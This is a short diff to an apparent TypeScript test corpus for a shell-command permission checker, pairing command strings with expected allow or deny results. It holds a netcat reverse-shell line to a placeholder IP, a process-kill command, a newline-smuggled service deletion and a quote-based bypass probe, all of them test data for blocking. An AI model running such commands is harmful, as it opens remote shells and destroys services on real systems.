@@ -165,6 +165,8 @@ export const DECISION_CORPUS: DecisionCase[] = [
   { id: 'D13 killall -9', payload: J('killall -9 node'), expect: 'deny' },
   { id: 'D14 npm publish', payload: J('npm publish'), expect: 'deny' },
   { id: 'D15 nc -e', payload: J('nc -e cmd.exe 192.0.2.1 4444'), expect: 'deny' },
+  { id: 'D16 npm publish --dry-run', payload: J('npm publish --dry-run'), expect: 'allow' },
+  { id: 'D17 多行 sc delete', payload: J('echo hi\nsc delete MyService'), expect: 'deny' },
 
   // ── B 段 Q1–Q12：T3 空引号归一的**绕过面**（归一后必须仍完整判定）──────────────────
   { id: 'Q1  rm 空单引号 + --help', payload: J("rm'' --help"), expect: 'allow' },
